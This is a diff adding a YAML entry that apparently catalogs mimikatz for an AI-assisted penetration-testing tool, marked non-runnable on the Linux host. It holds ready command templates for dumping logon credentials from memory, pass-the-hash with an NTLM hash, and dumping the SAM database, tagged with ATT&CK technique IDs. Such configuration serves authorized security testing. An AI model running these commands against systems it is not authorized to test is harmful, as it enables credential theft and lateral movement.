@@ -1,0 +1,18 @@
+name: mimikatz
+purpose: Windows credential extraction tool
+binary: mimikatz
+platform: windows
+# Reference-only: a native Windows binary that does not run on this Linux/Kali
+# host. The assistant may discuss it and suggest commands, but the UI shows no
+# Run button and the executor refuses to run it.
+runnable: false
+invocations:
+  - description: Dump credentials
+    template: 'mimikatz "privilege::debug" "sekurlsa::logonpasswords" exit'
+  - description: Pass the hash
+    template: 'mimikatz "sekurlsa::pth /user:{user} /ntlm:{hash} /domain:{domain}" exit'
+  - description: Dump SAM
+    template: 'mimikatz "lsadump::sam" exit'
+attack_technique_ids:
+  - T1003.001
+  - T1550.002
